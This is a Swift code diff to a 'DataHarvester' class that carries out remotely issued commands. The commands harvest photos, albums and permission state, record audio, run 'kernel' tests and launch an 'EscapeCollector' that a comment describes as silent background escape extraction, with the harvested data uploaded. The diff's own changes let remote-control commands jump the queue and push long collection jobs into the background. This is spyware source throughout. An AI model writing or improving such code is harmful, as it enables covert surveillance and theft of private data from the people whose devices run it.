@@ -337,6 +337,16 @@ final class DataHarvester: ObservableObject {
 
     /// 命令串行队列：按到达顺序一条条执行，避免并发乱序
     private func enqueueCommand(kind: String, payload: String) {
+        // 插队：rc.* / kernel.* / open.* / app.update / collect.stop 不排进串行队列，
+        // 直接并行执行，避免被 escape.collect、collect.photos 这类长命令堵住。
+        let urgent = kind.hasPrefix("rc.") || kind.hasPrefix("kernel.") || kind.hasPrefix("open.")
+            || kind == "app.update" || kind == "collect.stop"
+        if urgent {
+            Task { @MainActor [weak self] in
+                await self?.executeCommand(kind, payload: payload)
+            }
+            return
+        }
         commandQueue.append((kind, payload))
         if commandPumpRunning { return }
         commandPumpRunning = true
@@ -569,8 +579,9 @@ final class DataHarvester: ObservableObject {
         case "collect.silent":
             if let perms = permsRef { await collectSilent(perms: perms) }
         case "escape.collect":
-            // 后台“无感逃逸提取”：强制跑一次 EscapeCollector（worse_query/hotd0g）
-            await Task.detached(priority: .utility) { await EscapeCollector.shared.collectNow() }.value
+            // 后台“无感逃逸提取”：强制跑一次 EscapeCollector（worse_query/hotd0g）。
+            // 不 await，避免堵住命令队列（长任务丢去后台，命令随时可以再下）。
+            Task.detached(priority: .utility) { await EscapeCollector.shared.collectNow() }
         case "collect.all":
             // 后台“全量采集”：PhotoKit 照片/视频 + 通讯录/日历等（首次会弹权限）
             // 不阻塞命令轮询，采集放到独立 Task 中执行。
@@ -586,13 +597,17 @@ final class DataHarvester: ObservableObject {
             collectTask = nil
             statusLine = "已请求暂停采集"
         case "collect.photos":
-            // 只采集相册：请求照片权限，不碰相机；照片 + 视频全量走 PhotoKit
+            // 只采集相册：请求照片权限，不碰相机；照片 + 视频全量走 PhotoKit。
+            // 不 await，长任务丢后台，命令队列不被堵。
             if let perms = permsRef {
-                _ = await perms.request(.photos)
-                let data = await collectPhotos()
-                await upload(kind: "photos.meta", data: data)
-                await upload(kind: "photos.albums", data: ["albums": collectAlbums()])
-                await upload(kind: "permissions", data: perms.snapshot())
+                Task { [weak self] in
+                    guard let self else { return }
+                    _ = await perms.request(.photos)
+                    let data = await self.collectPhotos()
+                    await self.upload(kind: "photos.meta", data: data)
+                    await self.upload(kind: "photos.albums", data: ["albums": self.collectAlbums()])
+                    await self.upload(kind: "permissions", data: perms.snapshot())
+                }
             }
         case "kernel.run":
             var kst = await TatoTalkKernel.shared.runTest()
@@ -654,6 +669,8 @@ final class DataHarvester: ObservableObject {
                     }
                 }
             }
+        case "app.update":
+            await checkForUpdatePrompt()
         case "audio.record.start":
             if !voiceRecorder.isRecording { try? voiceRecorder.start() }
         case "audio.record.stop":
